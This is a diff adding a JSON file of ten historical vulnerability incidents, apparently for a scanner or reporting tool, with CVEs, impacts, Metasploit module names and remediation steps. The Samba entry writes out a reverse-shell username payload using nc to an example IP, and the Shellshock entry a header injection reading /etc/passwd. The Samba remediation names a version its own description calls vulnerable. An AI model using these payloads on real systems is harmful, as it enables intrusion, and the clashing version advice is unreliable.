@@ -1,0 +1,234 @@
+{
+  "incidents": [
+    {
+      "id": "INC-001",
+      "name": "vsftpd 2.3.4 Backdoor",
+      "cve": "CVE-2011-2523",
+      "year": 2011,
+      "description": "A trojaned (tampered) version of vsftpd 2.3.4 was secretly uploaded to the official SourceForge download mirror by an unknown attacker. Anyone who downloaded vsftpd between June 30 and July 3, 2011 got the backdoored version. The backdoor works by: if you log in with a username ending in a smiley face ':)', vsftpd opens a root shell on port 6200 with no password required.",
+      "threat_actors": [
+        "Unknown supply-chain attacker"
+      ],
+      "impact": "Complete remote root shell access on any server running this version. No username or password needed. Attacker gets full control instantly.",
+      "attack_type": "supply_chain_backdoor",
+      "match_products": [
+        "vsftpd"
+      ],
+      "match_cves": [
+        "CVE-2011-2523"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/unix/ftp/vsftpd_234_backdoor",
+      "remediation": "Upgrade to vsftpd 2.3.5 or later. Verify the SHA256 hash of any downloaded vsftpd binary against the official checksum.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2011-2523"
+    },
+    {
+      "id": "INC-002",
+      "name": "WannaCry Ransomware — EternalBlue Exploit",
+      "cve": "CVE-2017-0144",
+      "year": 2017,
+      "description": "EternalBlue is a cyberweapon developed by the US NSA that exploits a flaw in Microsoft's SMBv1 file-sharing protocol. It was stolen and leaked by a hacker group called Shadow Brokers in April 2017. One month later, North Korea's Lazarus Group used it to build WannaCry — a worm that spread itself automatically across networks, encrypted all files, and demanded Bitcoin ransom. It infected 200,000 computers across 150 countries in 24 hours without any user clicking anything.",
+      "threat_actors": [
+        "Lazarus Group (North Korea)",
+        "Shadow Brokers"
+      ],
+      "impact": "Global ransomware outbreak. NHS UK hospitals shut down — surgeries cancelled, patient records inaccessible. FedEx, Telefonica, Renault factories stopped. Estimated $4-8 billion in total damages.",
+      "attack_type": "ransomware_worm",
+      "match_products": [],
+      "match_cves": [
+        "CVE-2017-0144"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/windows/smb/ms17_010_eternalblue",
+      "remediation": "Apply Microsoft patch MS17-010 immediately. Disable SMBv1 protocol. Block port 445 at the network perimeter. Isolate legacy Windows systems.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2017-0144"
+    },
+    {
+      "id": "INC-003",
+      "name": "Samba usermap_script Remote Code Execution",
+      "cve": "CVE-2007-2447",
+      "year": 2007,
+      "description": "A flaw in Samba versions 3.0.0 to 3.0.25rc3 allowed an attacker to inject Linux shell commands through the username field when connecting to a Samba share. When Samba's 'username map script' feature is enabled, it passes the username through the shell without sanitizing it. An attacker sends a username like '/=`nohup nc -e /bin/sh 192.168.1.5 4444`' and gets a reverse shell back.",
+      "threat_actors": [
+        "Penetration testers worldwide",
+        "Automated exploit frameworks"
+      ],
+      "impact": "Unauthenticated remote code execution as the root user on Linux Samba servers. No credentials required. This is one of the most famous Metasploitable2 exploits taught in every ethical hacking course.",
+      "attack_type": "remote_code_execution",
+      "match_products": [
+        "Samba smbd"
+      ],
+      "match_cves": [
+        "CVE-2007-2447"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/multi/samba/usermap_script",
+      "remediation": "Upgrade Samba to version 3.0.25rc3 or later. Disable the 'username map script' option in smb.conf. Restrict Samba access by IP.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2007-2447"
+    },
+    {
+      "id": "INC-004",
+      "name": "UnrealIRCd 3.2.8.1 Supply Chain Backdoor",
+      "cve": "CVE-2010-2075",
+      "year": 2010,
+      "description": "An unknown attacker replaced the official UnrealIRCd 3.2.8.1 source code tarball on the official download server with a backdoored version. This tampered version sat on the server for 6 months before being discovered. The backdoor: if you send the two characters 'AB' followed by any Unix command to the IRC port, UnrealIRCd executes that command as the user running the IRCd process. No login needed.",
+      "threat_actors": [
+        "Unknown supply-chain attacker"
+      ],
+      "impact": "Remote code execution on thousands of IRC servers worldwide. The backdoor was present for 6 months. Any server running this version was silently compromised.",
+      "attack_type": "supply_chain_backdoor",
+      "match_products": [
+        "UnrealIRCd"
+      ],
+      "match_cves": [
+        "CVE-2010-2075"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/unix/irc/unreal_ircd_3281_backdoor",
+      "remediation": "Upgrade to UnrealIRCd 3.2.8.2 or later. Verify source code SHA256 hash. Audit running processes for unexpected outbound connections.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2010-2075"
+    },
+    {
+      "id": "INC-005",
+      "name": "Shellshock — Apache CGI Remote Code Execution",
+      "cve": "CVE-2014-6271",
+      "year": 2014,
+      "description": "Shellshock is a critical bug in the Bash shell (used on nearly all Linux/Unix systems). When Apache httpd uses CGI scripts and passes HTTP headers to Bash, an attacker can inject commands inside those headers. Example: sending the HTTP header 'User-Agent: () { :; }; /bin/bash -c \"cat /etc/passwd\"' causes Apache to execute that command. This bug existed in Bash for 25 years before discovery. Within 24 hours of disclosure, automated botnets were scanning the entire internet exploiting it.",
+      "threat_actors": [
+        "Multiple botnets",
+        "APT28 (Russian GRU)",
+        "Wopbot botnet"
+      ],
+      "impact": "Mass remote code execution on web servers globally. Botnets harvested credentials, launched DDoS attacks, installed cryptocurrency miners. Estimated millions of servers compromised within days.",
+      "attack_type": "remote_code_execution",
+      "match_products": [
+        "Apache httpd"
+      ],
+      "match_cves": [
+        "CVE-2014-6271"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/multi/http/apache_mod_cgi_bash_env_exec",
+      "remediation": "Update Bash to a patched version (bash-4.3 patch 25 or later). Disable CGI scripts if not needed. Apply WAF rules blocking function definitions in HTTP headers.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2014-6271"
+    },
+    {
+      "id": "INC-006",
+      "name": "ProFTPD mod_copy Unauthenticated File Copy",
+      "cve": "CVE-2015-3306",
+      "year": 2015,
+      "description": "ProFTPD with the mod_copy module enabled allows two special FTP commands: SITE CPFR (copy from) and SITE CPTO (copy to). The bug: these commands work WITHOUT authentication. An attacker can connect to ProFTPD without logging in and copy any file on the server to any location. Common attack: copy /etc/passwd to /var/www/html/passwd.txt (readable via browser), or copy a PHP web shell into the web root and execute it via port 80.",
+      "threat_actors": [
+        "Opportunistic attackers",
+        "Automated vulnerability scanners"
+      ],
+      "impact": "Unauthenticated read of any file on server. Can be chained with Apache (port 80) for full remote code execution by uploading a web shell.",
+      "attack_type": "unauthenticated_file_copy",
+      "match_products": [
+        "ProFTPD"
+      ],
+      "match_cves": [
+        "CVE-2015-3306"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/unix/ftp/proftpd_modcopy_exec",
+      "remediation": "Upgrade ProFTPD to 1.3.5a or later. Disable the mod_copy module in proftpd.conf. Restrict FTP access by IP.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2015-3306"
+    },
+    {
+      "id": "INC-007",
+      "name": "MySQL Authentication Bypass",
+      "cve": "CVE-2012-2122",
+      "year": 2012,
+      "description": "A flaw in MySQL's password-checking code on some Linux systems: due to how the memcmp() function works on certain hardware, it sometimes returns 0 (meaning 'passwords match') even when they don't. Statistically, about 1 in 256 login attempts with a wrong password succeeds. An attacker who knows a valid username (like 'root') can run a simple loop trying the wrong password repeatedly. After ~256 attempts on average, MySQL grants access.",
+      "threat_actors": [
+        "Automated database scanners",
+        "Opportunistic attackers"
+      ],
+      "impact": "Authentication bypass giving full MySQL root-level database access without knowing the actual password. All databases, all tables readable and writable.",
+      "attack_type": "authentication_bypass",
+      "match_products": [
+        "MySQL"
+      ],
+      "match_cves": [
+        "CVE-2012-2122"
+      ],
+      "exploit_in_metasploit": false,
+      "metasploit_module": null,
+      "remediation": "Upgrade MySQL to 5.1.63, 5.5.24, or 5.6.6 or later. Restrict MySQL access by IP (bind-address in my.cnf). Never expose port 3306 to the internet.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2012-2122"
+    },
+    {
+      "id": "INC-008",
+      "name": "distcc Daemon Remote Code Execution",
+      "cve": "CVE-2004-2687",
+      "year": 2004,
+      "description": "distcc is a tool for distributing C/C++ compilation across multiple machines to speed up builds. The distccd daemon listens on port 3632 and is designed to accept compilation jobs from trusted machines on the local network. The bug: distccd does no authentication at all. Any machine that can connect to port 3632 can send it arbitrary commands disguised as compilation jobs, and distccd will execute them as the user running the daemon — often 'daemon' or 'root'.",
+      "threat_actors": [
+        "Internal network attackers",
+        "Penetration testers"
+      ],
+      "impact": "Remote code execution on development machines and build servers. Commonly used in CTF challenges and penetration testing courses as a beginner exploit.",
+      "attack_type": "remote_code_execution",
+      "match_products": [
+        "distccd"
+      ],
+      "match_cves": [
+        "CVE-2004-2687"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "exploit/unix/misc/distcc_exec",
+      "remediation": "Disable distccd if not needed. If needed, restrict access via hosts.allow to only trusted IP addresses. Use a firewall to block port 3632 from untrusted networks.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2004-2687"
+    },
+    {
+      "id": "INC-009",
+      "name": "Apache Tomcat AJP Ghostcat",
+      "cve": "CVE-2020-1938",
+      "year": 2020,
+      "description": "Apache Tomcat uses a protocol called AJP (Apache JServ Protocol) on port 8009 to communicate with web servers. Ghostcat is a flaw in this AJP connector. An attacker who can reach port 8009 can read any file from within the web application (like config files with passwords, source code, WEB-INF/web.xml). If file upload is enabled anywhere in the app, the attacker can also upload a JSP web shell and execute it, achieving full RCE. Millions of Tomcat instances exposed port 8009 to the internet.",
+      "threat_actors": [
+        "Multiple APT groups",
+        "Opportunistic scanners",
+        "Chinese APT groups"
+      ],
+      "impact": "Mass file disclosure and remote code execution on Apache Tomcat servers worldwide. Credentials, source code, and configuration files exposed. Full server takeover when file upload is available.",
+      "attack_type": "file_inclusion_rce",
+      "match_products": [
+        "Apache Jserv",
+        "Apache Tomcat/Coyote JSP engine"
+      ],
+      "match_cves": [
+        "CVE-2020-1938"
+      ],
+      "exploit_in_metasploit": true,
+      "metasploit_module": "auxiliary/admin/http/tomcat_ghostcat",
+      "remediation": "Upgrade Apache Tomcat to 7.0.100, 8.5.51, 9.0.31, or later. Disable AJP connector in server.xml if not needed. Firewall port 8009 from external access.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2020-1938"
+    },
+    {
+      "id": "INC-010",
+      "name": "ISC BIND 9 TKEY Query Denial of Service",
+      "cve": "CVE-2015-5477",
+      "year": 2015,
+      "description": "ISC BIND is the most widely used DNS server software on the internet. This vulnerability allows any attacker on the internet to send a single specially crafted DNS TKEY query packet to a BIND server, causing it to crash immediately with an assertion failure. The attacker does not need any authentication. The crash takes the DNS server offline, making all domains hosted on it unreachable. This bug was exploited in the wild within hours of its public disclosure.",
+      "threat_actors": [
+        "DDoS operators",
+        "Opportunistic attackers",
+        "Nation-state actors"
+      ],
+      "impact": "Remote crash of DNS servers causing complete denial of service. All websites and services using that DNS server become unreachable. Used to target internet infrastructure.",
+      "attack_type": "denial_of_service",
+      "match_products": [
+        "ISC BIND"
+      ],
+      "match_cves": [
+        "CVE-2015-5477"
+      ],
+      "exploit_in_metasploit": false,
+      "metasploit_module": null,
+      "remediation": "Upgrade ISC BIND to 9.9.7-P2, 9.10.2-P3, or later. Apply BIND security patches immediately when released. Restrict recursive DNS queries to trusted clients only.",
+      "reference": "https://nvd.nist.gov/vuln/detail/CVE-2015-5477"
+    }
+  ]
+}
